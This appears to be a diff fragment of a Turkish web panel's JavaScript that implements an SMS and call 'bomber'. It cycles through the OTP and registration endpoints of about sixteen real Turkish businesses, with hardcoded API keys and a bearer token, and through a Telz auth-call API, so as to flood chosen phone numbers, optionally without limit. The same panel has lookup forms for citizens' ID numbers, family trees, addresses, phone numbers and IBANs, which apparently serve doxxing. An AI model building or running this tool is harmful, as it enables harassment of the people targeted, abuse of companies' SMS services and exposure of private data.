+                name: "Kim GBiister",
+                url: "https://3uptzlakwi.execute-api.eu-west-1.amazonaws.com:443/api/auth/send-otp",
+                method: "POST",
+                data: (phone) => ({ msisdn: `90${phone}` }),
+                check: (response) => response.status === 200
+            },
+            {
+                name: "Tıkla Gelsin",
+                url: "https://www.tiklagelsin.com/user/graphql",
+                method: "POST",
+                data: (phone) => ({
+                    operationName: "GENERATE_OTP",
+                    variables: {
+                        phone: `+90${phone}`,
+                        challenge: generateUUID(),
+                        deviceUniqueId: `web_${generateUUID()}`
+                    },
+                    query: "mutation GENERATE_OTP($phone: String, $challenge: String, $deviceUniqueId: String) { generateOtp(phone: $phone, challenge: $challenge, deviceUniqueId: $deviceUniqueId) }"
+                }),
+                check: (response) => response.status === 200
+            },
+            {
+                name: "BIM",
+                url: "https://bim.veesk.net:443/service/v1.0/account/login",
+                method: "POST",
+                data: (phone) => ({ phone: phone }),
+                check: (response) => response.status === 200
+            },
+            {
+                name: "Bodrum",
+                url: "https://gandalf.orwi.app:443/api/user/requestOtp",
+                method: "POST",
+                data: (phone) => ({ gsm: `+90${phone}`, source: "orwi" }),
+                headers: {
+                    "Content-Type": "application/json",
+                    "Accept": "application/json",
+                    "Apikey": "Ym9kdW0tYmVsLTMyNDgyxLFmajMyNDk4dDNnNGg5xLE4NDNoZ3bEsXV1OiE"
+                },
+                check: (response) => response.status === 200
+            },
+            {
+                name: "Domino's Pizza",
+                url: "https://frontend.dominos.com.tr:443/api/customer/sendOtpCode",
+                method: "POST",
+                data: (phone, email) => ({ 
+                    email: email, 
+                    isSure: false, 
+                    mobilePhone: phone 
+                }),
+                headers: {
+                    "Authorization": "Bearer eyJhbGciOiJBMTI4S1ciLCJlbmMiOiJBMTI4Q0JDLUhTMjU2IiwidHlwIjoiSldUIn0.ITty2sZk16QOidAMYg4eRqmlBxdJhBhueRLSGgSvcN3wj4IYX11FBA.N3uXdJFQ8IAFTnxGKOotRA.7yf_jrCVfl-MDGJjxjo3M8SxVkatvrPnTBsXC5SBe30x8edSBpn1oQ5cQeHnu7p0ccgUBbfcKlYGVgeOU3sLDxj1yVLE_e2bKGyCGKoIv-1VWKRhOOpT_2NJ-BtqJVVoVnoQsN95B6OLTtJBlqYAFvnq6NiQCpZ4o1OGNhep1TNSHnlUU6CdIIKWwaHIkHl8AL1scgRHF88xiforpBVSAmVVSAUoIv8PLWmp3OWMLrl5jGln0MPAlST0OP9Q964ocXYRfAvMhEwstDTQB64cVuvVgC1D52h48eihVhqNArU6-LGK6VNriCmofXpoDRPbctYs7V4MQdldENTrmVcMVUQtZJD-5Ev1PmcYr858ClLTA7YdJ1C6okphuDasvDufxmXSeUqA50-nghH4M8ofAi6HJlpK_P0x_upqAJ6nvZG2xjmJt4Pz_J5Kx_tZu6eLoUKzZPU3k2kJ4KsqaKRfT4ATTEH0k15OtOVH7po8lNwUVuEFNnEhpaiibBckipJodTMO8AwC4eZkuhjeffmf9A.QLpMS6EUu7YQPZm1xvjuXg"
+                },
+                check: (response) => response.isSuccess === true
+            },
+            {
+                name: "Uysal Market",
+                url: "https://api.uysalmarket.com.tr:443/api/mobile-users/send-register-sms",
+                method: "POST",
+                data: (phone) => ({ phone_number: phone }),
+                check: (response) => response.status === 200
+            },
+            {
+                name: "Köfteci Yusuf",
+                url: "https://gateway.poskofteciyusuf.com:1283/auth/auth/smskodugonder",
+                method: "POST",
+                data: (phone) => ({
+                    FireBaseCihazKey: null,
+                    FirmaId: 82,
+                    GuvenlikKodu: null,
+                    Telefon: `90${phone}`
+                }),
+                check: (response) => response.Success === true
+            },
+            {
+                name: "Komagene",
+                url: "https://gateway.komagene.com.tr:443/auth/auth/smskodugonder",
+                method: "POST",
+                data: (phone) => ({ FirmaId: 32, Telefon: `90${phone}` }),
+                check: (response) => response.Success === true
+            },
+            {
+                name: "YAPP",
+                url: "https://yapp.com.tr:443/api/mobile/v1/register",
+                method: "POST",
+                data: (phone, email) => ({
+                    app_version: "1.1.5",
+                    code: "tr",
+                    device_model: "iPhone8,5",
+                    device_name: "thomas",
+                    device_type: "I",
+                    device_version: "15.8.3",
+                    email: email,
+                    firstname: "shelby",
+                    is_allow_to_communication: "1",
+                    language_id: "2",
+                    lastname: "yilmaz",
+                    phone_number: phone,
+                    sms_code: ""
+                }),
+                check: (response) => response.status === 200
+            },
+            {
+                name: "Evidea",
+                url: "https://www.evidea.com:443/users/register/",
+                method: "POST",
+                data: (phone, email) => ({
+                    first_name: "thomas",
+                    last_name: "can",
+                    email: email,
+                    email_allowed: "false",
+                    sms_allowed: "true",
+                    password: "31ABC..abc31",
+                    phone: `0${phone}`,
+                    confirm: "true"
+                }),
+                headers: {
+                    "Content-Type": "multipart/form-data; boundary=fDlwSzkZU9DW5MctIxOi4EIsYB9LKMR1zyb5dOuiJpjpQoK1VPjSyqdxHfqPdm3iHaKczi"
+                },
+                check: (response) => response.status === 202
+            },
+            {
+                name: "345 Digital",
+                url: "https://api.345dijital.com:443/api/users/register",
+                method: "POST",
+                data: (phone) => ({
+                    email: "",
+                    name: "thomas",
+                    phoneNumber: `+90${phone}`,
+                    surname: "Bas"
+                }),
+                check: (response) => response.error !== "E-Posta veya telefon zaten kayıtlı!"
+            },
+            {
+                name: "Suiste",
+                url: "https://suiste.com:443/api/auth/code",
+                method: "POST",
+                data: (phone) => ({
+                    action: "register",
+                    device_id: "2390ED28-075E-465A-96DA-DFE8F84EB330",
+                    full_name: "thomas yilmaz",
+                    gsm: phone,
+                    is_advertisement: "1",
+                    is_contract: "1",
+                    password: "thomas31"
+                }),
+                headers: {
+                    "Content-Type": "application/x-www-form-urlencoded; charset=utf-8"
+                },
+                check: (response) => response.code === "common.success"
+            },
+            {
+                name: "Porty",
+                url: "https://panel.porty.tech:443/api.php?",
+                method: "POST",
+                data: (phone) => ({
+                    job: "start_login",
+                    phone: phone
+                }),
+                headers: {
+                    "Token": "q2zS6kX7WYFRwVYArDdM66x72dR6hnZASZ"
+                },
+                check: (response) => response.status === "success"
+            },
+            {
+                name: "ORWI",
+                url: "https://gandalf.orwi.app:443/api/user/requestOtp",
+                method: "POST",
+                data: (phone) => ({ gsm: `+90${phone}`, source: "orwi" }),
+                headers: {
+                    "Apikey": "YWxpLTEyMzQ1MTEyNDU2NTQzMg"
+                },
+                check: (response) => response.status === 200
+            },
+            {
+                name: "Naos Stars",
+                url: "https://api.naosstars.com:443/api/smsSend/9c9fa861-cc5d-43b0-b4ea-1b541be15350",
+                method: "POST",
+                data: (phone) => ({
+                    telephone: `+90${phone}`,
+                    type: "register"
+                }),
+                check: (response) => response.status === 200
+            },
+            {
+                name: "Metro",
+                url: "https://mobile.metro-tr.com:443/api/mobileAuth/validateSmsSend",
+                method: "POST",
+                data: (phone) => ({
+                    methodType: "2",
+                    mobilePhoneNumber: phone
+                }),
+                check: (response) => response.status === "success"
+            }
+        ];
+
+        // Bomber Durumu
+        let bomberState = {
+            active: false,
+            paused: false,
+            type: null,
+            phones: [],
+            currentPhoneIndex: 0,
+            iterationCount: 0,
+            startTime: null,
+            interval: null,
+            successCount: 0,
+            failedCount: 0
+        };
+
+        // Yardımcı fonksiyonlar
+        function generateUUID() {
+            return 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, function(c) {
+                var r = Math.random() * 16 | 0, v = c == 'x' ? r : (r & 0x3 | 0.8);
+                return v.toString(16);
+            });
+        }
+
+        function generateRandomEmail() {
+            const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+            let email = '';
+            for (let i = 0; i < 8; i++) {
+                email += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            return email + '@hotmail.com';
+        }
+
+        // Menü Toggle
+        const menuToggle = document.getElementById('menuToggle');
+        const sidebar = document.getElementById('sidebar');
+        const mainContent = document.getElementById('mainContent');
+
+        menuToggle.addEventListener('click', () => {
+            sidebar.classList.toggle('active');
+            mainContent.classList.toggle('sidebar-open');
+        });
+
+        // Menü Butonları Yönetimi
+        document.querySelectorAll('.menu-btn').forEach(button => {
+            button.addEventListener('click', function() {
+                const isActive = this.classList.contains('active');
+                
+                // Tüm butonları kapat
+                document.querySelectorAll('.menu-btn').forEach(btn => {
+                    btn.classList.remove('active');
+                });
+                
+                // Tüm submenüleri kapat
+                document.querySelectorAll('.submenu').forEach(menu => {
+                    menu.classList.remove('active');
+                });
+                
+                // Eğer buton aktif değilse, sadece bu butonu aktif yap
+                if (!isActive) {
+                    this.classList.add('active');
+                    const category = this.getAttribute('data-category');
+                    const submenu = document.getElementById(`${category}-submenu`);
+                    if (submenu) {
+                        submenu.classList.add('active');
+                    }
+                }
+            });
+        });
+
+        // Query Butonları Yönetimi
+        document.querySelectorAll('.query-btn').forEach(button => {
+            button.addEventListener('click', function() {
+                // Tüm query button'ları pasif yap
+                document.querySelectorAll('.query-btn').forEach(btn => {
+                    btn.classList.remove('active');
+                });
+                
+                // Bu button'ı aktif yap
+                this.classList.add('active');
+                
+                // Giriş ekranını gizle, sorgu ekranını göster
+                document.getElementById('welcome-screen').style.display = 'none';
+                document.getElementById('query-screens').style.display = 'block';
+                
+                // İlgili sorgu formunu göster
+                const queryType = this.getAttribute('data-query');
+                showQueryForm(queryType);
+                
+                // Mobilde menüyü kapat
+                if (window.innerWidth <= 768) {
+                    sidebar.classList.remove('active');
+                    mainContent.classList.remove('sidebar-open');
+                }
+            });
+        });
+
+        // Sorgu Formu Göster
+        function showQueryForm(queryType) {
+            // Önceki içeriği temizle
+            document.getElementById('query-screens').innerHTML = '';
+            
+            if (queryType.includes('bomber')) {
+                showBomberForm(queryType);
+            } else {
+                showRegularQueryForm(queryType);
+            }
+        }
+
+        // Bomber Formunu Göster
+        function showBomberForm(bomberType) {
+            const container = document.createElement('div');
+            container.className = 'query-container active';
+            container.id = `${bomberType}-form`;
+            
+            let title = '';
+            if (bomberType === 'sms-bomber') title = 'SMS BOMBER';
+            else if (bomberType === 'call-bomber') title = 'ARAMA BOMBER';
+            else title = 'COMBO BOMBER';
+            
+            container.innerHTML = `
+                <div class="bomber-section">
+                    <h2 class="bomber-title">${title}</h2>
+                    
+                    ${bomberType === 'combo-bomber' ? `
+                    <div class="bomber-options">
+                        <div class="option-btn active" data-type="sms">SMS Bomber</div>
+                        <div class="option-btn" data-type="call">Arama Bomber</div>
+                        <div class="option-btn" data-type="combo">Combo (SMS+Arama)</div>
+                    </div>
+                    ` : ''}
+                    
+                    <div class="bomber-form">
+                        <div class="form-group">
+                            <label for="bomber-phones"><i class="fas fa-phone"></i> Telefon Numaraları</label>
+                            <div class="multi-input">
+                                <input type="text" class="form-control" id="bomber-phone-input" placeholder="5xxxxxxxxx (virgülle ayırarak çoklu giriş)">
+                                <button type="button" class="add-btn" id="add-phone-btn">
+                                    <i class="fas fa-plus"></i>
+                                </button>
+                            </div>
+                            <div class="phone-list" id="phone-list"></div>
+                        </div>
+                        
+                        ${bomberType !== 'call-bomber' ? `
+                        <div class="form-group">
+                            <label for="sms-count"><i class="fas fa-bomb"></i> SMS Sayısı (Her API için)</label>
+                            <select class="form-control" id="sms-count">
+                                <option value="1">1 SMS</option>
+                                <option value="5">5 SMS</option>
+                                <option value="10" selected>10 SMS</option>
+                                <option value="15">15 SMS</option>
+                                <option value="20">20 SMS</option>
+                                <option value="50">50 SMS</option>
+                                <option value="100">100 SMS</option>
+                                <option value="999999">Sınırsız</option>
+                            </select>
+                        </div>
+                        ` : ''}
+                        
+                        ${bomberType !== 'sms-bomber' ? `
+                        <div class="form-group">
+                            <label for="call-count"><i class="fas fa-phone-alt"></i> Arama Sayısı</label>
+                            <select class="form-control" id="call-count">
+                                <option value="1">1 Arama</option>
+                                <option value="5">5 Arama</option>
+                                <option value="10" selected>10 Arama</option>
+                                <option value="15">15 Arama</option>
+                                <option value="20">20 Arama</option>
+                                <option value="50">50 Arama</option>
+                                <option value="100">100 Arama</option>
+                                <option value="999999">Sınırsız</option>
+                            </select>
+                        </div>
+                        ` : ''}
+                        
+                        <div class="form-group">
+                            <label for="delay"><i class="fas fa-clock"></i> Gecikme (ms)</label>
+                            <input type="number" class="form-control" id="delay" value="100" min="50" max="5000">
+                        </div>
+                        
+                        <div class="control-buttons">
+                            <button type="button" class="control-btn start" id="start-bomber">
+                                <i class="fas fa-play"></i> BAŞLAT
+                            </button>
+                            <button type="button" class="control-btn pause" id="pause-bomber" style="display: none;">
+                                <i class="fas fa-pause"></i> DURDUR
+                            </button>
+                            <button type="button" class="control-btn stop" id="stop-bomber" style="display: none;">
+                                <i class="fas fa-stop"></i> DUR
+                            </button>
+                        </div>
+                    </div>
+                    
+                    <div class="result-box" id="bomber-result">
+                        <div class="result-header">
+                            <div class="result-title">${title} DURUMU</div>
+                            <div id="status-indicator">
+                                <span class="status-indicator status-stopped"></span>
+                                <span>DURDU</span>
+                            </div>
+                        </div>
+                        <div class="result-content" id="bomber-logs"></div>
+                    </div>
+                </div>
+            `;
+            
+            document.getElementById('query-screens').appendChild(container);
+            
+            // Event listener'ları ekle
+            initializeBomberForm(bomberType);
+        }
+
+        // Bomber Formunu Başlat
+        function initializeBomberForm(bomberType) {
+            const phoneInput = document.getElementById('bomber-phone-input');
+            const addBtn = document.getElementById('add-phone-btn');
+            const phoneList = document.getElementById('phone-list');
+            const startBtn = document.getElementById('start-bomber');
+            const pauseBtn = document.getElementById('pause-bomber');
+            const stopBtn = document.getElementById('stop-bomber');
+            
+            let phones = [];
+            
+            // Telefon ekleme
+            addBtn.addEventListener('click', function() {
+                const input = phoneInput.value.trim();
+                if (input) {
+                    const phoneNumbers = input.split(',').map(p => p.trim().replace('+', '').replace(/\s/g, ''));
+                    
+                    phoneNumbers.forEach(phone => {
+                        if (phone.match(/^5\d{9}$/)) {
+                            if (!phones.includes(phone)) {
+                                phones.push(phone);
+                                updatePhoneList();
+                            }
+                        } else {
+                            addLog(`⚠️ Geçersiz numara formatı: ${phone}`, 'warning');
+                        }
+                    });
+                    
+                    phoneInput.value = '';
+                }
+            });
+            
+            // Enter ile ekleme
+            phoneInput.addEventListener('keypress', function(e) {
+                if (e.key === 'Enter') {
+                    addBtn.click();
+                }
+            });
+            
+            // Telefon listesini güncelle
+            function updatePhoneList() {
+                phoneList.innerHTML = '';
+                phones.forEach((phone, index) => {
+                    const item = document.createElement('div');
+                    item.className = 'phone-item';
+                    item.innerHTML = `
+                        <span>${phone}</span>
+                        <span class="remove-phone" data-index="${index}">
+                            <i class="fas fa-times"></i>
+                        </span>
+                    `;
+                    phoneList.appendChild(item);
+                });
+                
+                // Silme butonlarına event ekle
+                document.querySelectorAll('.remove-phone').forEach(btn => {
+                    btn.addEventListener('click', function() {
+                        const index = parseInt(this.getAttribute('data-index'));
+                        phones.splice(index, 1);
+                        updatePhoneList();
+                    });
+                });
+            }
+            
+            // Option butonları (combo bomber için)
+            if (bomberType === 'combo-bomber') {
+                document.querySelectorAll('.option-btn').forEach(btn => {
+                    btn.addEventListener('click', function() {
+                        document.querySelectorAll('.option-btn').forEach(b => b.classList.remove('active'));
+                        this.classList.add('active');
+                    });
+                });
+            }
+            
+            // Bomber kontrol butonları
+            startBtn.addEventListener('click', function() {
+                if (phones.length === 0) {
+                    addLog('❌ Lütfen en az bir telefon numarası ekleyin!', 'failed');
+                    return;
+                }
+                
+                bomberState.active = true;
+                bomberState.paused = false;
+                bomberState.phones = [...phones];
+                bomberState.currentPhoneIndex = 0;
+                bomberState.iterationCount = 0;
+                bomberState.successCount = 0;
+                bomberState.failedCount = 0;
+                bomberState.startTime = new Date();
+                
+                if (bomberType === 'combo-bomber') {
+                    const selectedType = document.querySelector('.option-btn.active').getAttribute('data-type');
+                    bomberState.type = selectedType;
+                } else {
+                    bomberState.type = bomberType === 'sms-bomber' ? 'sms' : 'call';
+                }
+                
+                startBtn.style.display = 'none';
+                pauseBtn.style.display = 'inline-block';
+                stopBtn.style.display = 'inline-block';
+                
+                updateStatusIndicator('active');
+                addLog(`🚀 ${getBomberTitle(bomberState.type)} başlatıldı!`, 'info');
+                addLog(`📱 Hedefler: ${phones.join(', ')}`, 'info');
+                
+                startBomberLoop();
+            });
+            
+            pauseBtn.addEventListener('click', function() {
+                bomberState.paused = !bomberState.paused;
+                if (bomberState.paused) {
+                    pauseBtn.innerHTML = '<i class="fas fa-play"></i> DEVAM';
+                    updateStatusIndicator('paused');
+                    addLog('⏸️ Bomber duraklatıldı', 'warning');
+                } else {
+                    pauseBtn.innerHTML = '<i class="fas fa-pause"></i> DURDUR';
+                    updateStatusIndicator('active');
+                    addLog('▶️ Bomber devam ediyor', 'info');
+                }
+            });
+            
+            stopBtn.addEventListener('click', function() {
+                stopBomber();
+            });
+            
+            // Status indicator güncelleme
+            function updateStatusIndicator(status) {
+                const indicator = document.querySelector('#status-indicator .status-indicator');
+                const text = document.querySelector('#status-indicator span:last-child');
+                
+                indicator.className = 'status-indicator';
+                if (status === 'active') {
+                    indicator.classList.add('status-active');
+                    text.textContent = 'ÇALIŞIYOR';
+                } else if (status === 'paused') {
+                    indicator.classList.add('status-paused');
+                    text.textContent = 'DURAKLATILDI';
+                } else {
+                    indicator.classList.add('status-stopped');
+                    text.textContent = 'DURDU';
+                }
+            }
+        }
+
+        // Bomber Döngüsünü Başlat
+        async function startBomberLoop() {
+            while (bomberState.active) {
+                if (bomberState.paused) {
+                    await sleep(1000);
+                    continue;
+                }
+                
+                const phone = bomberState.phones[bomberState.currentPhoneIndex];
+                
+                if (bomberState.type === 'sms' || bomberState.type === 'combo') {
+                    await runSMSBomber(phone);
+                }
+                
+                if (bomberState.type === 'call' || bomberState.type === 'combo') {
+                    await runCallBomber(phone);
+                }
+                
+                bomberState.currentPhoneIndex++;
+                bomberState.iterationCount++;
+                
+                if (bomberState.currentPhoneIndex >= bomberState.phones.length) {
+                    bomberState.currentPhoneIndex = 0;
+                }
+                
+                const delay = parseInt(document.getElementById('delay').value) || 100;
+                await sleep(delay);
+                
+                // İstatistikleri güncelle
+                updateBomberStats();
+            }
+        }
+
+        // SMS Bomber Çalıştır
+        async function runSMSBomber(phone) {
+            const smsCount = parseInt(document.getElementById('sms-count').value) || 10;
+            const isUnlimited = smsCount === 999999;
+            
+            let count = 0;
+            
+            while ((isUnlimited || count < smsCount) && bomberState.active && !bomberState.paused) {
+                for (const api of smsApis) {
+                    if (!bomberState.active || bomberState.paused) break;
+                    
+                    try {
+                        const email = generateRandomEmail();
+                        let data = api.data(phone, email);
+                        
+                        const headers = {
+                            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
+                            'Accept': 'application/json',
+                            ...api.headers
+                        };
+                        
+                        const response = await fetch(api.url, {
+                            method: api.method,
+                            headers: headers,
+                            body: api.method === 'POST' ? JSON.stringify(data) : null
+                        });
+                        
+                        let result;
+                        try {
+                            result = await response.json();
+                        } catch {
+                            result = { status: response.status };
+                        }
+                        
+                        if (api.check(result)) {
+                            bomberState.successCount++;
+                            addLog(`✅ SMS [${phone}] --> ${api.name}`, 'success');
+                        } else {
+                            bomberState.failedCount++;
+                            addLog(`❌ SMS [${phone}] --> ${api.name}`, 'failed');
+                        }
+                        
+                    } catch (error) {
+                        bomberState.failedCount++;
+                        addLog(`⚠️ SMS Hatası [${phone}] --> ${api.name}: ${error.message}`, 'failed');
+                    }
+                    
+                    await sleep(50);
+                }
+                
+                count++;
+                
+                if (!isUnlimited && count >= smsCount) {
+                    break;
+                }
+            }
+        }
+
+        // Arama Bomber Çalıştır (Python kodundaki sistem)
+        async function runCallBomber(phone) {
+            const callCount = parseInt(document.getElementById('call-count').value) || 10;
+            const isUnlimited = callCount === 999999;
+            
+            let count = 0;
+            
+            while ((isUnlimited || count < callCount) && bomberState.active && !bomberState.paused) {
+                try {
+                    // Python kodundaki Telz API'sini simüle ediyoruz
+                    const ts = Math.round(Date.now());
+                    const androidid = generateRandomString(16);
+                    const uid = generateUUID();
+                    
+                    const installData = {
+                        androidid: androidid,
+                        app_version: '17.5.17',
+                        event: 'install',
+                        google_exists: 'yes',
+                        os: 'android',
+                        os_version: '9',
+                        play_market: true,
+                        ts: ts,
+                        uuid: uid
+                    };
+                    
+                    const callData = {
+                        androidid: androidid,
+                        app_version: '17.5.17',
+                        attempt: '0',
+                        event: 'auth_call',
+                        lang: 'ar',
+                        os: 'android',
+                        os_version: '9',
+                        phone: `+${phone}`,
+                        ts: ts,
+                        uuid: uid
+                    };
+                    
+                    // İlk istek (install)
+                    const installResponse = await fetch('https://api.telz.com/app/install', {
+                        method: 'POST',
+                        headers: {
+                            'User-Agent': 'Telz-Android/17.5.17',
+                            'Content-Type': 'application/json'
+                        },
+                        body: JSON.stringify(installData)
+                    });
+                    
+                    if (installResponse.ok) {
+                        // İkinci istek (auth_call)
+                        const callResponse = await fetch('https://api.telz.com/app/authcall', {
+                            method: 'POST',
+                            headers: {
+                                'User-Agent': 'Telz-Android/17.5.17',
+                                'Content-Type': 'application/json'
+                            },
+                            body: JSON.stringify(callData)
+                        });
+                        
+                        if (callResponse.ok) {
+                            bomberState.successCount++;
+                            addLog(`✅ Arama [${phone}] --> Telz API`, 'success');
+                        } else {
+                            bomberState.failedCount++;
+                            addLog(`❌ Arama [${phone}] --> Telz API`, 'failed');
+                        }
+                    } else {
+                        bomberState.failedCount++;
+                        addLog(`❌ Arama Hazırlık [${phone}] --> Telz API`, 'failed');
+                    }
+                    
+                } catch (error) {
+                    bomberState.failedCount++;
+                    addLog(`⚠️ Arama Hatası [${phone}]: ${error.message}`, 'failed');
+                }
+                
+                count++;
+                
+                if (!isUnlimited && count >= callCount) {
+                    break;
+                }
+                
+                await sleep(1000); // 1 saniye bekle
+            }
+        }
+
+        // Bomber'ı Durdur
+        function stopBomber() {
+            bomberState.active = false;
+            bomberState.paused = false;
+            
+            document.getElementById('start-bomber').style.display = 'inline-block';
+            document.getElementById('pause-bomber').style.display = 'none';
+            document.getElementById('stop-bomber').style.display = 'none';
+            
+            updateStatusIndicator('stopped');
+            
+            const duration = bomberState.startTime ? 
+                Math.round((new Date() - bomberState.startTime) / 1000) : 0;
+            
+            addLog(`🛑 Bomber durduruldu!`, 'info');
+            addLog(`📊 İstatistikler:`, 'info');
+            addLog(`   ✅ Başarılı: ${bomberState.successCount}`, 'success');
+            addLog(`   ❌ Başarısız: ${bomberState.failedCount}`, 'failed');
+            addLog(`   🔄 Toplam Iterasyon: ${bomberState.iterationCount}`, 'info');
+            addLog(`   ⏱️ Süre: ${duration} saniye`, 'info');
+            addLog(`   📱 Hedefler: ${bomberState.phones.join(', ')}`, 'info');
+            
+            // Toplam sorgu sayısını güncelle
+            const totalQueries = document.getElementById('totalQueries');
+            const currentCount = parseInt(totalQueries.textContent.replace(',', '')) || 0;
+            totalQueries.textContent = (currentCount + bomberState.successCount + bomberState.failedCount).toLocaleString();
+        }
+
+        // Bomber İstatistiklerini Güncelle
+        function updateBomberStats() {
+            const duration = bomberState.startTime ? 
+                Math.round((new Date() - bomberState.startTime) / 1000) : 0;
+            
+            const stats = document.querySelector('.result-header');
+            if (stats) {
+                const statsText = `
+                    <div style="font-size: 12px; color: #ccc;">
+                        ✅: ${bomberState.successCount} | 
+                        ❌: ${bomberState.failedCount} | 
+                        🔄: ${bomberState.iterationCount} | 
+                        ⏱️: ${duration}s
+                    </div>
+                `;
+                
+                const existingStats = stats.querySelector('.bomber-stats');
+                if (existingStats) {
+                    existingStats.innerHTML = statsText;
+                } else {
+                    const statsDiv = document.createElement('div');
+                    statsDiv.className = 'bomber-stats';
+                    statsDiv.innerHTML = statsText;
+                    stats.appendChild(statsDiv);
+                }
+            }
+        }
+
+        // Yardımcı fonksiyonlar
+        function generateRandomString(length) {
+            const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+            let result = '';
+            for (let i = 0; i < length; i++) {
+                result += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            return result;
+        }
+
+        function sleep(ms) {
+            return new Promise(resolve => setTimeout(resolve, ms));
+        }
+
+        function getBomberTitle(type) {
+            const titles = {
+                'sms': 'SMS Bomber',
+                'call': 'Arama Bomber',
+                'combo': 'Combo Bomber'
+            };
+            return titles[type] || 'Bomber';
+        }
+
+        function addLog(message, type) {
+            const logsContainer = document.getElementById('bomber-logs');
+            if (!logsContainer) return;
+            
+            const logElement = document.createElement('div');
+            logElement.className = `log-entry log-${type}`;
+            logElement.textContent = `[${new Date().toLocaleTimeString()}] ${message}`;
+            logsContainer.appendChild(logElement);
+            logsContainer.scrollTop = logsContainer.scrollHeight;
+            
+            // Result box'ı göster
+            const resultBox = document.getElementById('bomber-result');
+            if (resultBox) {
+                resultBox.classList.add('active');
+            }
+        }
+
+        // Normal Sorgu Formunu Göster
+        function showRegularQueryForm(queryType) {
+            const formContainer = document.createElement('div');
+            formContainer.className = 'query-container active';
+            formContainer.id = `${queryType}-form`;
+            
+            // Form başlığı
+            const formTitle = document.createElement('h2');
+            formTitle.className = 'query-title';
+            formTitle.style.cssText = `
+                font-size: 36px;
+                color: #fff;
+                text-align: center;
+                margin-bottom: 40px;
+                padding-bottom: 20px;
+                border-bottom: 3px solid #fff;
+                letter-spacing: 2px;
+                font-weight: bold;
+            `;
+            formTitle.innerHTML = `${getQueryTitle(queryType)} SORGUSU`;
+            formContainer.appendChild(formTitle);
+            
+            // Formu oluştur
+            const form = document.createElement('form');
+            form.className = 'query-form';
+            form.id = `${queryType}-query-form`;
+            
+            // Input alanlarını oluştur
+            const inputFields = createInputFields(queryType);
+            form.appendChild(inputFields);
+            
+            // Submit butonu
+            const submitBtn = document.createElement('button');
+            submitBtn.type = 'submit';
+            submitBtn.className = 'submit-btn';
+            submitBtn.innerHTML = `
+                <i class="fas fa-search"></i> 
+                ${getQueryTitle(queryType)} SORGULA
+            `;
+            form.appendChild(submitBtn);
+            
+            // Result box
+            const resultBox = document.createElement('div');
+            resultBox.className = 'result-box';
+            resultBox.id = `${queryType}-result`;
+            resultBox.innerHTML = `
+                <div class="result-header">
+                    <div class="result-title">${getQueryTitle(queryType)} SORGUSU SONUCU</div>
+                </div>
+                <div class="result-content"></div>
+            `;
+            
+            formContainer.appendChild(form);
+            formContainer.appendChild(resultBox);
+            document.getElementById('query-screens').appendChild(formContainer);
+            
+            // Form submit event'i ekle
+            form.addEventListener('submit', function(e) {
+                e.preventDefault();
+                handleQuerySubmit(queryType);
+            });
+        }
+
+        // Sorgu Başlıklarını Getir
+        function getQueryTitle(queryType) {
+            const titles = {
+                'aile': 'AİLE',
+                'soyagaci': 'SOY AĞACI',
+                'sulale': 'SÜLALE',
+                'es': 'EŞ',
+                'tumiletisim': 'TÜM İLETİŞİM',
+                'adresvegsm': 'ADRES VE GSM',
+                'tcvegsm': 'TC VE GSM',
+                'profil': 'PROFİL',
+                'tcgsm': 'TC GSM',
+                'adsoyadpro': 'AD SOYAD PRO',
+                'adsoyad': 'AD SOYAD',
+                'operator': 'OPERATÖR',
+                'gsmtc': 'GSM TC',
+                'iban': 'IBAN',
+                'log': 'SİTE LOG',
+                'jandarma-ihbar': 'JANDARMA İHBAR',
+                'yas': 'YAŞ',
+                'tc2': 'TC 2',
+                'adres': 'ADRES',
+                'haneadres': 'HANE ADRES',
+                'ailebuyuklugu': 'AİLE BÜYÜKLÜĞÜ',
+                'sulaledenteyzesorgu': 'SÜLALE TEYZE',
+                'sulaledenhalasorgu': 'SÜLALE HALA',
+                'sms-bomber': 'SMS BOMBER',
+                'call-bomber': 'ARAMA BOMBER',
+                'combo-bomber': 'COMBO BOMBER'
+            };
+            return titles[queryType] || queryType.toUpperCase();
+        }
+
+        // Input Alanlarını Oluştur
+        function createInputFields(queryType) {
+            const container = document.createElement('div');
+            
+            switch(queryType) {
+                case 'adsoyadpro':
+                    container.innerHTML = `
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label for="${queryType}-ad"><i class="fas fa-user"></i> Ad</label>
+                                <input type="text" class="form-control" id="${queryType}-ad" placeholder="Ad giriniz" required>
+                            </div>
+                            <div class="form-group">
+                                <label for="${queryType}-soyad"><i class="fas fa-user"></i> Soyad</label>
+                                <input type="text" class="form-control" id="${queryType}-soyad" placeholder="Soyad giriniz" required>
+                            </div>
+                        </div>
+                    `;
+                    break;
+                    
+                case 'adsoyad':
+                    container.innerHTML = `
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label for="${queryType}-ad"><i class="fas fa-user"></i> Ad</label>
+                                <input type="text" class="form-control" id="${queryType}-ad" placeholder="Ad giriniz" required>
+                            </div>
+                            <div class="form-group">
+                                <label for="${queryType}-soyad"><i class="fas fa-user"></i> Soyad</label>
+                                <input type="text" class="form-control" id="${queryType}-soyad" placeholder="Soyad giriniz" required>
+                            </div>
+                        </div>
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label for="${queryType}-il"><i class="fas fa-city"></i> İl</label>
+                                <input type="text" class="form-control" id="${queryType}-il" placeholder="İl giriniz">
+                            </div>
+                            <div class="form-group">
+                                <label for="${queryType}-ilce"><i class="fas fa-map-pin"></i> İlçe</label>
+                                <input type="text" class="form-control" id="${queryType}-ilce" placeholder="İlçe giriniz">
+                            </div>
+                        </div>
+                    `;
+                    break;
+                    
+                case 'jandarma-ihbar':
+                    container.innerHTML = `
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label for="${queryType}-tc">TC Kimlik No</label>
+                                <input type="text" class="form-control" id="${queryType}-tc" placeholder="TC kimlik no" maxlength="11" required>
+                            </div>
+                            <div class="form-group">
+                                <label for="${queryType}-ad">Ad</label>
+                                <input type="text" class="form-control" id="${queryType}-ad" placeholder="Ad" required>
+                            </div>
+                        </div>
+                        <div class="form-row">
+                            <div class="form-group">
+                                <label for="${queryType}-soyad">Soyad</label>
